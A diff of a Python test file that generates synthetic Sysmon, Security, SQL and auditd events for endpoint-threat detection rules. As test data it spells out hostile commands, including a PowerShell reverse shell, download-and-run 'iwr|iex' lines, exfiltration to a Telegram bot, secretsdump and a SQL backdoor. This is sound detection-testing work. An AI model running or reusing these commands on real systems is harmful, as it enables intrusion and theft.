@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
-"""Test cases for the 202000-202799 rules and the Sysmon Event 29 rules (109212, 128101-128114), injected into a
-throwaway manager by run_tests.sh.
+"""Test cases for the 202000-202799 rules, the Endpoint Threats rules (203000-203399) and the Sysmon Event 29 rules
+(109212, 128101-128114), injected into a throwaway manager by run_tests.sh.
 
 Every rule in these files has at least one case that must end on it, at its level. Near misses must not end on the
 rule, and controls must stay on the stock or SOCFortress rule they ended on before. Events go through analysisd's
@@ -66,15 +66,18 @@ def guid(n):
     return "{6f11ba40-6133-6aef-4e01-%012d}" % n
 
 
-def proc(image, cmdline, parent=r"C:\Windows\explorer.exe", parent_cmd=None, ofn="-", rule="-"):
-    return winevt(SYSMON, 1, 1, {
+def proc(image, cmdline, parent=r"C:\Windows\explorer.exe", parent_cmd=None, ofn="-", rule="-", **over):
+    """Sysmon 1. over sets other fields by name (description, company, integrityLevel, user)."""
+    data = {
         "ruleName": rule, "utcTime": "2026-12-02 10:00:00.000", "processGuid": guid(N[0]), "processId": "4321",
         "image": image, "fileVersion": "-", "description": "-", "product": "-", "company": "-",
         "originalFileName": ofn, "commandLine": cmdline, "currentDirectory": "C:\\Users\\alice\\", "user": SAMPLE_ACCOUNT,
         "logonGuid": "{6f11ba40-6133-6aef-e703-000000000000}", "logonId": "0x3e7", "terminalSessionId": "1",
         "integrityLevel": "Medium", "hashes": "SHA256=" + "0" * 64, "parentProcessGuid": guid(999999),
         "parentProcessId": "4100", "parentImage": parent, "parentCommandLine": parent_cmd or parent,
-        "parentUser": SAMPLE_ACCOUNT})
+        "parentUser": SAMPLE_ACCOUNT}
+    data.update(over)
+    return winevt(SYSMON, 1, 1, data)
 
 
 def remote_thread(source, target):
@@ -107,10 +110,10 @@ def fileexec(image, target, rule="-", user=SAMPLE_ACCOUNT, eid=29):
         "hashes": "SHA1=%s,MD5=%s,SHA256=%s,IMPHASH=%s" % ("1" * 40, "2" * 32, "3" * 64, "4" * 32)})
 
 
-def regset(image, key, details):
+def regset(image, key, details, user=SAMPLE_ACCOUNT):
     return winevt(SYSMON, 13, 13, {
         "ruleName": "-", "eventType": "SetValue", "utcTime": "2026-12-02 10:00:00.000", "processGuid": guid(1),
-        "processId": "4321", "image": image, "targetObject": key, "details": details, "user": SAMPLE_ACCOUNT})
+        "processId": "4321", "image": image, "targetObject": key, "details": details, "user": user})
 
 
 LSASS = r"C:\Windows\system32\lsass.exe"
@@ -682,6 +685,395 @@ def sysmon_eid29():
     ]
 
 
+# ---------------------------------------------------------------------------------------------------
+# Endpoint Threats (203000-203399)
+# ---------------------------------------------------------------------------------------------------
+
+SEC_FAILURE = dict(AUDIT_CHANNEL, keywords="0x8010000000000000")
+NETLOGON = {"providerName": "NETLOGON", "providerGuid": "{00000000-0000-0000-0000-000000000000}", "version": "0",
+            "level": "3", "opcode": "0", "keywords": "0x80000000000000", "channel": "System"}
+ESENT = {"providerName": "ESENT", "providerGuid": "{478ea8a8-00be-4ba6-8e75-8b9dc7db9f78}", "version": "0",
+         "level": "4", "opcode": "0", "keywords": "0x80000000000000", "channel": "Application"}
+# SQL Server Audit writes Level 0 with the Audit Success keyword.
+MSSQL = {"providerName": "MSSQLSERVER", "providerGuid": "{00000000-0000-0000-0000-000000000000}", "version": "0",
+         "level": "0", "opcode": "0", "keywords": "0x80a0000000000000", "channel": "Application"}
+PWSH_LOG = {"providerName": "Microsoft-Windows-PowerShell", "providerGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+            "version": "1", "level": "5", "opcode": "15", "keywords": "0x0",
+            "channel": "Microsoft-Windows-PowerShell/Operational"}
+T0 = "2026-12-02 10:00:00.000"
+EXPLORER = r"C:\Windows\explorer.exe"
+SVCHOST = r"C:\Windows\System32\svchost.exe"
+SCHEDULE = r"C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule"
+RUNDLL = r"C:\Windows\System32\rundll32.exe"
+REG = r"C:\Windows\System32\reg.exe"
+PYTHON = r"C:\Python312\python.exe"
+RUN_KEY = r"HKU\S-1-5-21-1-2-3-1104\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"
+EXT_CMD = r'C:\Windows\system32\cmd.exe /d /c "C:\ProgramData\ext\host.bat" chrome-extension://abcdefghijklmnopabcdefghijklmnop/'
+LITELLM = "kI2NF9TQ1JJUFQgPSAi", "bW9kZWxzLmxpdGVsbG0uY2xvdWQ"
+LAYOUTS = r"C:\Program Files\Common Files\microsoft shared\Web Server Extensions\16\TEMPLATE\LAYOUTS"
+REVSHELL = ("$client = New-Object System.Net.Sockets.TCPClient('10.0.0.1',4444);$stream = $client.GetStream();"
+            "[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;"
+            "$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);"
+            "$sendback = (iex $data 2>&1 | Out-String );$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback);"
+            "$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()")
+XOR_CMD = ("$b=(" + ", ".join(str(100 + i) for i in range(32)) + "); ($b|%{[char]($_ -bxor 7)}) -join ''|iex")
+
+
+def netconn(image, ip, port, initiated="true"):
+    return winevt(SYSMON, 3, 3, {
+        "ruleName": "-", "utcTime": T0, "processGuid": guid(1), "processId": "4321", "image": image,
+        "user": SAMPLE_ACCOUNT, "protocol": "tcp", "initiated": initiated, "sourceIsIpv6": "false",
+        "sourceIp": "10.0.5.21", "sourceHostname": "-", "sourcePort": "50123", "sourcePortName": "-",
+        "destinationIsIpv6": "false", "destinationIp": ip, "destinationHostname": "-", "destinationPort": port,
+        "destinationPortName": "-"})
+
+
+def driverload(loaded, signed="false", signature="-"):
+    return winevt(SYSMON, 6, 5, {
+        "ruleName": "-", "utcTime": T0, "imageLoaded": loaded, "hashes": "SHA256=" + "1" * 64, "signed": signed,
+        "signature": signature, "signatureStatus": "Unavailable"})
+
+
+def imageload(image, loaded, signature="Microsoft Windows", signed="true"):
+    return winevt(SYSMON, 7, 7, {
+        "ruleName": "-", "utcTime": T0, "processGuid": guid(1), "processId": "4321", "image": image,
+        "imageLoaded": loaded, "fileVersion": "-", "description": "-", "product": "-", "company": "-",
+        "originalFileName": "-", "hashes": "SHA256=" + "2" * 64, "signed": signed, "signature": signature,
+        "signatureStatus": "Valid", "user": SAMPLE_ACCOUNT})
+
+
+def stream(image, target):
+    return winevt(SYSMON, 15, 15, {
+        "ruleName": "-", "utcTime": T0, "processGuid": guid(1), "processId": "4321", "image": image,
+        "targetFilename": target, "creationUtcTime": T0, "hash": "SHA256=" + "3" * 64, "contents": "-",
+        "user": SAMPLE_ACCOUNT})
+
+
+def pipe(image, name, user=SAMPLE_ACCOUNT):
+    return winevt(SYSMON, 17, 17, {
+        "ruleName": "-", "eventType": "CreatePipe", "utcTime": T0, "processGuid": guid(1), "processId": "4321",
+        "pipeName": name, "image": image, "user": user})
+
+
+def dnsq(image, query):
+    return winevt(SYSMON, 22, 22, {
+        "ruleName": "-", "utcTime": T0, "processGuid": guid(1), "processId": "4321", "queryName": query,
+        "queryStatus": "0", "queryResults": "::ffff:203.0.113.10;", "image": image, "user": SAMPLE_ACCOUNT})
+
+
+def with_message(event, text):
+    event["system"]["message"] = text
+    return event
+
+
+def task_created(name, content):
+    xml = ('<?xml version="1.0" encoding="UTF-16"?>\r\n<Task version="1.2" xmlns="http://schemas.microsoft.com/'
+           'windows/2004/02/mit/task"><Actions Context="Author">%s</Actions></Task>' % content)
+    return winevt(AUDIT_CHANNEL, 4698, 12804, {
+        "subjectUserSid": "S-1-5-21-1-2-3-1104", "subjectUserName": "alice", "subjectDomainName": "CONTOSO",
+        "subjectLogonId": "0x8d1f2", "taskName": name, "taskContent": xml, "clientProcessStartKey": "0",
+        "clientProcessId": "4321", "parentProcessId": "4100", "rpcCallClientLocality": "0", "fQDN": "ws01.contoso.local"})
+
+
+def exec_action(command, arguments=""):
+    return "<Exec><Command>%s</Command><Arguments>%s</Arguments></Exec>" % (command, arguments)
+
+
+def account_renamed(old, new):
+    return winevt(AUDIT_CHANNEL, 4781, 13824, {
+        "oldTargetUserName": old, "newTargetUserName": new, "targetDomainName": "CONTOSO",
+        "targetSid": "S-1-5-21-1-2-3-1130", "subjectUserSid": "S-1-5-21-1-2-3-1120", "subjectUserName": "mallory",
+        "subjectDomainName": "CONTOSO", "subjectLogonId": "0x5a1c2", "privileges": "-"}, computer="dc01.contoso.local")
+
+
+def right_assigned(privileges):
+    return winevt(AUDIT_CHANNEL, 4704, 13570, {
+        "subjectUserSid": "S-1-5-21-1-2-3-1120", "subjectUserName": "mallory", "subjectDomainName": "CONTOSO",
+        "subjectLogonId": "0x5a1c2", "targetSid": "S-1-5-21-1-2-3-1121", "privilegeList": privileges},
+        computer="dc01.contoso.local")
+
+
+def share_access(share, name):
+    return winevt(AUDIT_CHANNEL, 5145, 12811, {
+        "subjectUserSid": "S-1-5-21-1-2-3-1120", "subjectUserName": "mallory", "subjectDomainName": "CONTOSO",
+        "subjectLogonId": "0x5a1c2", "objectType": "File", "ipAddress": "10.0.5.66", "ipPort": "50211",
+        "shareName": share, "shareLocalPath": "", "relativeTargetName": name, "accessMask": "0x12019f",
+        "accessList": "%%1538", "accessReason": "-"}, computer="srv01.contoso.local")
+
+
+def wfp_blocked(application):
+    return winevt(SEC_FAILURE, 5157, 12810, {
+        "processID": "2412", "application": application, "direction": "%%14593", "sourceAddress": "10.0.5.21",
+        "sourcePort": "50330", "destAddress": "52.239.1.10", "destPort": "443", "protocol": "6",
+        "filterRTID": "70212", "layerName": "%%14611", "layerRTID": "48"})
+
+
+def netlogon_5829():
+    return winevt(NETLOGON, 5829, 0, {"param1": "WS07$", "param2": "CONTOSO", "param3": "Windows 10 Pro",
+                                       "param4": "10.0 (19045)"}, computer="dc01.contoso.local")
+
+
+def esent(eid, text):
+    return with_message(winevt(ESENT, eid, 1, {"param1": "ntdsutil", "param2": "4512,D,0", "param3": text}), text)
+
+
+def sql_audit(action, object_name, statement):
+    text = ("Audit event: audit_schema_version:1\nevent_time:2026-12-02 10:00:00.0000000\nsequence_number:1\n"
+            "action_id:%s\nsucceeded:true\nsession_server_principal_name:CONTOSO\\mallory\nserver_instance_name:SQL01\n"
+            "database_name:master\nobject_name:%s\nstatement:%s\nadditional_information:\n" % (action, object_name, statement))
+    return with_message(winevt(MSSQL, 33205, 4, {"data": text}, computer="sql01.contoso.local"), text)
+
+
+def scriptblock(text):
+    return winevt(PWSH_LOG, 4104, 2, {"messageNumber": "1", "messageTotal": "1", "scriptBlockText": text,
+                                      "scriptBlockId": "{5c6f5d2b-1d2e-4f3a-9b8c-7d6e5f4a3b2c}", "path": ""})
+
+
+def audit_hex(arg):
+    """auditd writes an argument holding a space, a quote or a control character as upper-case hex, unquoted."""
+    if not arg or any(c in arg for c in ' "') or any(ord(c) < 0x21 or ord(c) > 0x7e for c in arg):
+        return arg.encode("utf-8").hex().upper()
+    return '"%s"' % arg
+
+
+def execve(*args):
+    n = nxt()
+    parts = " ".join("a%d=%s" % (i, audit_hex(a)) for i, a in enumerate(args))
+    return {"kind": "text", "location": "/var/log/audit/audit.log",
+            "event": "type=EXECVE msg=audit(1764669600.%03d:%d): argc=%d %s" % (n % 1000, 40000 + n, len(args), parts)}
+
+
+def syscall_exec(exe, comm):
+    n = nxt()
+    return {"kind": "text", "location": "/var/log/audit/audit.log",
+            "event": ('type=SYSCALL msg=audit(1764669600.%03d:%d): arch=c000003e syscall=59 success=yes exit=0 '
+                      'a0=55d4c1a0 a1=55d4c1b0 a2=55d4c1c0 a3=0 items=2 ppid=1200 pid=1234 auid=1000 uid=1000 gid=1000 '
+                      'euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=3 comm="%s" exe="%s" '
+                      'subj=unconfined key="exec"' % (n % 1000, 40000 + n, comm, exe))}
+
+
+def endpoint_process():
+    py_payload = "import base64;exec(base64.b64decode('%s%s%s'))" % (LITELLM[0], "QUJD", LITELLM[1])
+    autoit = r"C:\Users\alice\AppData\Roaming\WinUpd\host.exe"
+    return [
+        ("LiteLLM payload run by Python", proc(PYTHON, 'python.exe -c "%s"' % py_payload, ofn="python.exe"), "203000", 14),
+        ("ClickFix: browser starts PowerShell with a captcha note", proc(PS, 'powershell -w h -c "iwr http://198.51.100.7/a|iex" # I am not a robot - reCAPTCHA Verification ID: 2165', parent=r"C:\Program Files\Google\Chrome\Application\chrome.exe", ofn="PowerShell.EXE"), "203001", 13),
+        ("renamed AutoIt in AppData runs a script from AppData", proc(autoit, '"%s" C:\\Users\\alice\\AppData\\Roaming\\WinUpd\\data\\script.a3x' % autoit, company="AutoIt Consulting Ltd", description="AutoIt v3 Script"), "203002", 13),
+        ("program running from Public Music", proc(r"C:\Users\Public\Music\update.exe", r"C:\Users\Public\Music\update.exe"), "203003", 13),
+        ("BloodHound collector", proc(PS, "powershell -c Invoke-BloodHound -CollectionMethod All", ofn="PowerShell.EXE"), "203004", 13),
+        ("UAC bypass via CMSTPLUA starts cmd", proc(CMD, "cmd.exe /c whoami", parent=r"C:\Windows\SysWOW64\DllHost.exe", parent_cmd=r"C:\Windows\SysWOW64\DllHost.exe /Processid:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}", ofn="Cmd.Exe"), "203005", 14),
+        ("CMSTP /nf", proc(r"C:\Windows\System32\cmstp.exe", r"cmstp.exe /nf C:\Temp\x.inf", ofn="CMSTP.EXE"), "203006", 12),
+        ("CMSTP silent install from Public", proc(r"C:\Windows\System32\cmstp.exe", r"cmstp.exe /s /ns C:\Users\Public\x.inf", ofn="CMSTP.EXE"), "203007", 13),
+        ("Explorer shell stages a VBScript", proc(CMD, r"cmd /c xcopy x.vbs %appdata% & start wscript %appdata%\x.vbs & exit", ofn="Cmd.Exe"), "203008", 13),
+        ("command name split by empty quotes", proc(CMD, 'cmd /c po""wershell -c iwr http://198.51.100.7/a', ofn="Cmd.Exe"), "203009", 13),
+        ("curl output piped into cmd", proc(CMD, r"cmd /c curl -s -o %TEMP%\a.txt http://198.51.100.7/a & type %TEMP%\a.txt | cmd", ofn="Cmd.Exe"), "203010", 13),
+        ("batch file's curl polls a Telegram bot", proc(r"C:\Windows\System32\curl.exe", "curl -s https://api.telegram.org/bot123:ABC/getUpdates", parent=CMD, parent_cmd=r"C:\Windows\system32\cmd.exe /c C:\Users\alice\AppData\Local\Temp\run.bat", ofn="curl.exe"), "203011", 13),
+        ("wscript's curl sends to a Telegram bot", proc(r"C:\Windows\System32\curl.exe", "curl -F document=@x.zip https://api.telegram.org/bot123:ABC/sendDocument", parent=r"C:\Windows\System32\wscript.exe", parent_cmd=r"wscript.exe //B C:\Users\alice\notes.txt", ofn="curl.exe"), "203012", 13),
+        ("Dev Drive without antivirus filtering", proc(r"C:\Windows\System32\fsutil.exe", "fsutil devdrv enable /disallowAv", ofn="fsutil.exe"), "203013", 12),
+        ("Doppelganger by original file name", proc(r"C:\Users\alice\Downloads\dg.exe", r"C:\Users\alice\Downloads\dg.exe", ofn="Doppelganger.exe"), "203014", 14),
+        ("Doppelganger in a command line", proc(CMD, r"cmd /c C:\Tools\Doppelganger.exe", ofn="Cmd.Exe"), "203015", 14),
+        ("shell restores the browser session with a page", proc(CMD, "cmd.exe /C start chrome.exe --restore-last-session --hide-crash-restore-bubble --new-window https://login.example.com", ofn="Cmd.Exe"), "203016", 13),
+        ("WSUS web pool runs whoami", proc(r"C:\Windows\System32\whoami.exe", "whoami", parent=r"C:\Windows\System32\inetsrv\w3wp.exe", parent_cmd=r'c:\windows\system32\inetsrv\w3wp.exe -ap "WsusPool" -v "v4.0"', ofn="whoami.exe"), "203017", 14),
+        ("near miss: another IIS pool runs whoami", proc(r"C:\Windows\System32\whoami.exe", "whoami", parent=r"C:\Windows\System32\inetsrv\w3wp.exe", parent_cmd=r'c:\windows\system32\inetsrv\w3wp.exe -ap "DefaultAppPool"', ofn="whoami.exe"), "not 203017", None),
+        ("Shai-Hulud registers a GitHub runner", proc(CMD, "cmd /c config.cmd --url https://github.com/acme/repo --unattended --token AAAA --name SHA1HULUD", ofn="Cmd.Exe"), "203018", 14),
+        ("Shai-Hulud git branch", proc(r"C:\Program Files\Git\cmd\git.exe", "git checkout -b shai-hulud", ofn="git.exe"), "203019", 14),
+        ("FileFix: for /f with curl from Explorer", proc(CMD, "cmd /c for /f \"delims=\" %a in ('curl -s http://198.51.100.7/c') do call %a", ofn="Cmd.Exe"), "203020", 13),
+        ("WSUS service starts cmd", proc(CMD, "cmd.exe /c whoami", parent=r"C:\Program Files\Update Services\Services\WsusService.exe", ofn="Cmd.Exe"), "203021", 13),
+        ("regsvr32 /u unregisters Defender", proc(r"C:\Windows\System32\regsvr32.exe", r'regsvr32.exe /s /u "C:\Program Files\Windows Defender\MpOav.dll"', ofn="REGSVR32.EXE"), "203022", 13),
+        ("reg points a TypeLib at an internet script", proc(REG, r'reg add "HKCU\Software\Classes\TypeLib\{EAB22AC0-30C1-11CF-A7EB-0000C05BAE0B}\1.1\0\win32" /ve /d "script:https://198.51.100.7/a.sct" /f', parent=PS, ofn="reg.exe"), "203023", 14),
+        ("PowerShell downloads into Startup", proc(PS, r'powershell -c Invoke-WebRequest http://198.51.100.7/a.exe -OutFile "C:\Users\alice\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\a.exe"', ofn="PowerShell.EXE"), "203024", 13),
+        ("encoded PowerShell starts bitsadmin", proc(r"C:\Windows\System32\bitsadmin.exe", r"bitsadmin /transfer j http://198.51.100.7/a C:\Users\Public\a.exe", parent=PS, parent_cmd="powershell.exe -enc SQBFAFgA", ofn="bitsadmin.exe"), "203025", 13),
+        ("Private Character Editor starts cmd", proc(CMD, "cmd.exe", parent=r"C:\Windows\System32\eudcedit.exe", ofn="Cmd.Exe"), "203026", 13),
+        ("script from a public IP with a cache-busting timestamp", proc(PS, "powershell -c \"iex (irm ('http://45.61.1.10/a.ps1?t=' + [int](([datetime]::UtcNow - [datetime]'1970-01-01').TotalSeconds)))\"", ofn="PowerShell.EXE"), "203027", 13),
+        ("code read from a task description and run", proc(PS, 'powershell -command "iex (Get-ScheduledTask -TaskName Updater).Description"', ofn="PowerShell.EXE"), "203028", 13),
+        ("Python runs base64 code that downloads", proc(PYTHON, "python.exe -c \"import base64,urllib.request;exec(base64.b64decode(urllib.request.urlopen('http://198.51.100.7/p').read()))\"", ofn="python.exe"), "203029", 13),
+        ("pythonw in Temp runs a .pyc", proc(r"C:\Users\alice\AppData\Local\Temp\py\pythonw.exe", r"C:\Users\alice\AppData\Local\Temp\py\pythonw.exe C:\Users\alice\AppData\Local\Temp\py\a.pyc", ofn="pythonw.exe"), "203030", 13),
+        ("renamed Python runs a .pyc", proc(r"C:\ProgramData\svc\update.exe", r"C:\ProgramData\svc\update.exe C:\ProgramData\svc\lib.pyc", description="Python"), "203031", 13),
+        ("Impacket tool with -dc-ip", proc(PYTHON, "python.exe secretsdump.py -dc-ip 10.0.0.1 contoso/alice@dc01", ofn="python.exe"), "203032", 13),
+        ("PowerShell bypass starts pythonw with network code", proc(r"C:\Python312\pythonw.exe", "pythonw.exe -c \"exec(urllib.request.urlopen('http://198.51.100.7/s').read())\"", parent=PS, parent_cmd="powershell.exe -ExecutionPolicy Bypass -File x.ps1", ofn="pythonw.exe"), "203033", 13),
+        ("PsExec pushes an encryptor", proc(r"C:\Tools\PsExec64.exe", r"PsExec64.exe -accepteula \\* -c -d C:\Users\Public\encryptor.exe", ofn="psexec.c"), "203034", 14),
+        ("reg exports saved PuTTY sessions", proc(REG, r"reg export HKCU\Software\SimonTatham\PuTTY\Sessions C:\Users\Public\p.reg", parent=CMD, ofn="reg.exe"), "203035", 13),
+        ("fake browser notification helper", proc(r"C:\Users\Public\notification_helper.exe", r"C:\Users\Public\notification_helper.exe", ofn="notification_helper.exe"), "203036", 13),
+        ("near miss: Chrome's own notification helper", proc(r"C:\Program Files\Google\Chrome\Application\131.0.6778.86\notification_helper.exe", "notification_helper.exe", ofn="notification_helper.exe"), "not 203036", None),
+        ("CloudNotifications outside System32", proc(r"C:\Users\alice\AppData\Local\Temp\CloudNotifications.exe", "CloudNotifications.exe", ofn="CloudNotifications.exe"), "203037", 13),
+        ("renamed PowerShell runs hidden and encoded", proc(r"C:\Users\Public\svch.exe", "svch.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AA==", description="Windows PowerShell"), "203038", 13),
+        ("rundll32 runs JavaScript", proc(RUNDLL, 'rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication";document.write()', ofn="RUNDLL32.EXE"), "203039", 14),
+        ("rundll32 registers a numbered DLL", proc(RUNDLL, r"rundll32.exe C:\Users\alice\AppData\Local\Temp\x-123456789.dll,DllRegisterServer", ofn="RUNDLL32.EXE"), "203040", 13),
+        ("scheduled task runs encoded PowerShell through conhost", proc(r"C:\Windows\System32\conhost.exe", "conhost.exe --headless powershell -enc SQBFAFgA", parent=SVCHOST, parent_cmd=SCHEDULE, ofn="CONHOST.EXE"), "203041", 13),
+        ("bitsadmin looks up a file-sharing site", dnsq(r"C:\Windows\System32\bitsadmin.exe", "raw.githubusercontent.com"), "203050", 13),
+        ("Monero pool lookup", dnsq(r"C:\Users\Public\svc.exe", "pool.supportxmr.com"), "203051", 13),
+        ("ROUTER pipe created by a user program", pipe(r"C:\Users\alice\Downloads\p.exe", r"\ROUTER"), "203055", 13),
+        ("near miss: ROUTER pipe by svchost", pipe(SVCHOST, r"\ROUTER", user=r"NT AUTHORITY\SYSTEM"), "not 2030", None),
+        ("AceLauncher Run key", regset(r"C:\Users\alice\AppData\Roaming\AceLauncher\AceLauncher.exe", RUN_KEY + r"\Ace", r"C:\Users\alice\AppData\Roaming\AceLauncher\AceLauncher.exe"), "203060", 14),
+        ("known malware Run value name", regset(r"C:\Users\alice\AppData\Local\Temp\x.exe", RUN_KEY + r"\sys_compatibility_check", r"C:\Users\alice\AppData\Local\Temp\x.exe"), "203061", 14),
+        ("encoded PowerShell Run value", regset(REG, RUN_KEY + r"\Updater", "powershell -w hidden -enc SQBFAFgA"), "203062", 13),
+    ]
+
+
+def endpoint_sysmon_more():
+    sap = r"C:\usr\sap\PRD\J00\j2ee\cluster\apps\sap.com\irj\servlet_jsp\irj\root"
+    return [
+        ("FunkSec file", filecreate(r"C:\Users\Public\f.exe", r"C:\Users\alice\Documents\report.docx.funksec"), "203100", 14),
+        ("curl writes a DLL", filecreate(r"C:\Windows\System32\curl.exe", r"C:\Users\alice\AppData\Local\Temp\x.dll"), "203101", 12),
+        ("DPAPI backup key exported", filecreate(r"C:\Tools\m.exe", r"C:\Tools\ntds_capi_0_1a2b.pfx"), "203102", 14),
+        ("Doppelganger written", filecreate(r"C:\Windows\System32\curl.exe", r"C:\Tools\Doppelganger.exe"), "203103", 14),
+        ("Shai-Hulud workflow written", filecreate(NODE, r"C:\src\repo\.github\workflows\shai-hulud-workflow.yml"), "203104", 14),
+        ("ToolShell spinstall0.aspx", filecreate(r"C:\Windows\System32\inetsrv\w3wp.exe", LAYOUTS + r"\spinstall0.aspx"), "203105", 14),
+        ("PowerShell writes a page into LAYOUTS", filecreate(PS, LAYOUTS + r"\info.aspx"), "203106", 14),
+        ("file in a fake Windows folder", filecreate(PS, "C:\\Windows \\System32\\WinSAT.exe"), "203107", 13),
+        ("SAP Visual Composer web shell", filecreate(r"C:\usr\sap\PRD\J00\exe\jlaunch.exe", sap + r"\helper.jsp"), "203108", 14),
+        ("Adobe DLL injection protection changed", regset(r"C:\Program Files\Adobe\Acrobat DC\Acrobat\AcroCEF\AcroCEF.exe", r"HKU\S-1-5-21-1-2-3-1104\Software\Adobe\Adobe Acrobat\DC\DLLInjection\bBlockDllInjection", "DWORD (0x00000001)"), "203110", 12),
+        ("AMSI switched off for scripts", regset(REG, r"HKU\S-1-5-21-1-2-3-1104\SOFTWARE\Microsoft\Windows Script\Settings\AmsiEnable", "DWORD (0x00000000)"), "203111", 13),
+        ("Office VBA warnings off", regset(REG, r"HKU\S-1-5-21-1-2-3-1104\Software\Microsoft\Office\16.0\Word\Security\VbaWarnings", "DWORD (0x00000001)"), "203112", 12),
+        ("RDP bus device link changed by a user", regset(r"C:\Users\alice\Downloads\x.exe", r"HKLM\System\CurrentControlSet\Control\DeviceClasses\{28d78fad-5a12-11d1-ae5b-0000f803a8c2}\##?#ROOT#RDPBUS#0000#{28d78fad-5a12-11d1-ae5b-0000f803a8c2}\#\Device Parameters\SymbolicLinkValue", r"\??\C:\Users\alice\x"), "203113", 13),
+        ("TypeLib value points at an internet script", regset(REG, r"HKU\S-1-5-21-1-2-3-1104\Software\Classes\TypeLib\{EAB22AC0-30C1-11CF-A7EB-0000C05BAE0B}\1.1\0\win32\(Default)", "script:https://198.51.100.7/a.sct"), "203114", 14),
+        ("WER connects out over HTTPS: context", netconn(r"C:\Windows\System32\WerFault.exe", "20.42.65.92", "443"), "203120", 10),
+        ("WER connects out to another port", netconn(r"C:\Windows\System32\WerFault.exe", "198.51.100.7", "8080"), "203121", 13),
+        ("near miss: WER talks to localhost", netconn(r"C:\Windows\System32\WerFault.exe", "127.0.0.1", "8080"), "not 20312", None),
+        ("Chrome loads a libcef.dll", imageload(r"C:\Users\alice\AppData\Local\Temp\x\chrome.exe", r"C:\Users\alice\AppData\Local\Temp\x\libcef.dll"), "203125", 13),
+    ]
+
+
+def endpoint_windows_logs():
+    return [
+        ("FunkSec scheduled task", task_created(r"\funksec_update", exec_action(r"C:\Users\Public\f.exe")), "203130", 14),
+        ("AceLauncher scheduled task", task_created(r"\Ace", exec_action(r"C:\Users\alice\AppData\Roaming\AceLauncher\AceLauncher.exe")), "203131", 14),
+        ("PDFast updater task by its command", task_created(r"\Updater", exec_action(r"C:\Users\alice\AppData\Local\PDFast\upd.exe")), "203132", 14),
+        ("PDFast updater task by its name", task_created(r"\PDFast_updater_1", exec_action(r"C:\Users\alice\AppData\Local\PDFast\pdfast.exe")), "203133", 14),
+        ("task runs an encryptor", task_created(r"\Sync", exec_action(r"C:\Users\Public\encryptor_v2.exe")), "203134", 14),
+        ("TVInstallRestore task", task_created(r"\TVInstallRestore", exec_action(r"C:\ProgramData\tv\tv.exe")), "203135", 14),
+        ("task loads a .NET DLL into memory", task_created(r"\Loader", exec_action(PS, r"-c [Reflection.Assembly]::LoadFile('C:\Users\Public\a.dll')")), "203136", 13),
+        ("task runs Node.js minimised", task_created(r"\Agent", exec_action(CMD, r"/c start /min node.exe C:\Tools\agent.js")), "203137", 12),
+        ("task runs a known malware DLL", task_created(r"\Twain", exec_action(RUNDLL, r"C:\Users\Public\twain_96.dll,Start")), "203138", 14),
+        ("task runs a script from AppData with Node.js", task_created(r"\Sync2", exec_action(r"C:\Program Files\nodejs\node.exe", r"C:\Users\alice\AppData\Roaming\x\run.js")), "203139", 13),
+        ("task starts upd.exe", proc(r"C:\Users\alice\AppData\Local\PDFast\upd.exe", r"C:\Users\alice\AppData\Local\PDFast\upd.exe", parent=SVCHOST, parent_cmd=SCHEDULE), "203140", 14),
+        ("task loads a .NET DLL with PowerShell", proc(PS, r"powershell -c [Reflection.Assembly]::LoadFile('C:\Users\Public\a.dll')", parent=SVCHOST, parent_cmd=SCHEDULE, ofn="PowerShell.EXE"), "203141", 13),
+        ("task starts Node.js minimised", proc(CMD, r"cmd.exe /c start /min node.exe C:\Tools\agent.js", parent=SVCHOST, parent_cmd=SCHEDULE, ofn="Cmd.Exe"), "203142", 12),
+        ("rundll32 runs twain_96.dll", proc(RUNDLL, r"rundll32.exe C:\Users\Public\twain_96.dll,Start", ofn="RUNDLL32.EXE"), "203143", 14),
+        ("task starts Node.js on a script in AppData", proc(NODE, r'"C:\Program Files\nodejs\node.exe" C:\Users\alice\AppData\Roaming\x\run.js', parent=SVCHOST, parent_cmd=SCHEDULE, ofn="node.exe"), "203144", 13),
+        ("Sliver service", service("sliver", r"C:\Windows\Temp\sliver.exe"), "203150", 14),
+        ("computer account renamed without $ (noPac)", account_renamed("WS07$", "DC01"), "203151", 13),
+        ("near miss: user renamed", account_renamed("alice.old", "alice"), "not 203151", None),
+        ("SeEnableDelegationPrivilege granted", right_assigned("SeEnableDelegationPrivilege"), "203152", 13),
+        ("vulnerable Netlogon channel allowed", netlogon_5829(), "203153", 12),
+        ("remote command pipe over IPC$", share_access(r"\\*\IPC$", "RemCom_stdin-stdin"), "203154", 13),
+        ("near miss: PsExec's own pipe", share_access(r"\\*\IPC$", "PSEXESVC-WS07-1234-stdin"), "not 203154", None),
+        ("firewall blocks Defender for Endpoint", wfp_blocked(r"\device\harddiskvolume3\program files\windows defender advanced threat protection\mssense.exe"), "203155", 13),
+        ("AD database copy opened in Temp", esent(325, r"ntdsutil (4512,D,0) The database engine created a new database (1, C:\Users\alice\AppData\Local\Temp\ifm\Active Directory\ntds.dit). (Time=0 seconds)"), "203156", 14),
+        ("SQL login added to sysadmin", sql_audit("APRL", "sysadmin", "ALTER SERVER ROLE [sysadmin] ADD MEMBER [mallory]"), "203160", 13),
+        ("SQL database dropped", sql_audit("DL", "Sales", "DROP DATABASE Sales"), "203161", 12),
+        ("SQL audit switched off", sql_audit("AL", "Audit1", "ALTER SERVER AUDIT [Audit1] WITH (STATE = OFF)"), "203162", 13),
+        ("SQL startup procedure", sql_audit("EX", "sp_procoption", "EXEC sp_procoption N'backdoor', 'startup', N'on'"), "203163", 13),
+        ("xp_cmdshell run", sql_audit("EX", "xp_cmdshell", "EXEC xp_cmdshell 'whoami'"), "203164", 13),
